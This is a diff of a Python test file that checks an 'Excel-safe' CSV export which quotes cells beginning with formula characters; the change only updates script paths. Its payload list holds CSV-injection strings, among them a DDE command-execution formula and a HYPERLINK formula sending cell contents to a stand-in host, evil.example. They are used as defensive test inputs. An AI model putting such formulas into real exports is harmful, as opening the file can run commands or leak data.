@@ -1,8 +1,8 @@
 """Spreadsheet formula injection (CSV injection) in the server's CSV downloads, and the 'Excel-safe' variant.
 
 Default exports stay the unmodified machine format. `?safe=1` (CLI `--excel-safe`) writes the header line `# excel_safe=1` and puts
-one quote in front of every data cell that starts with = + - @ TAB CR LF (or a quote). scripts/merge_reviews.py and
-scripts/score_annotations.py remove exactly that quote, but only for files that carry the header line.
+one quote in front of every data cell that starts with = + - @ TAB CR LF (or a quote). scripts/analysis/merge_reviews.py and
+scripts/analysis/score_annotations.py remove exactly that quote, but only for files that carry the header line.
 Payloads are the ones from the security review."""
 import contextlib
 import csv
@@ -21,6 +21,7 @@ from server_helpers import ServerCase
 from test_server_annotate_scoring import TestTwoUsersThroughTheApiScoredByTheUnchangedScript as ScoringBase
 from test_server_export import load_script, read
 
+from script_path import script_path  # noqa: E402
 ROOT = Path(__file__).resolve().parent.parent
 PAYLOADS = ["=cmd|'/c calc'!A1", '=HYPERLINK("http://evil.example/?x="&A1,"click")', "+1+1", "-2+3", "@SUM(1,1)", "\t=1+1", "\r=1+1", "\n=1+1",
             "'=already quoted", "'plain quote"]
@@ -156,7 +157,7 @@ class TestReviewExportSafe(ServerCase):
         self.assertEqual(r.returncode, 0, r.stderr)
         f = next(out.glob("*excel-safe.csv"))
         self.assertTrue(f.read_text().startswith("# excel_safe=1\n"))
-        r = subprocess.run([sys.executable, str(ROOT / "scripts" / "merge_reviews.py"), "--in-dir", str(out), "--out-dir", str(self.tmp / "m")], capture_output=True, text=True, cwd=ROOT)
+        r = subprocess.run([sys.executable, str(script_path("merge_reviews.py")), "--in-dir", str(out), "--out-dir", str(self.tmp / "m")], capture_output=True, text=True, cwd=ROOT)
         self.assertEqual(r.returncode, 0, r.stderr)
         self.assertIn("=cmd|'/c calc'!A1", (self.tmp / "m" / "review_decisions.csv").read_text())
 
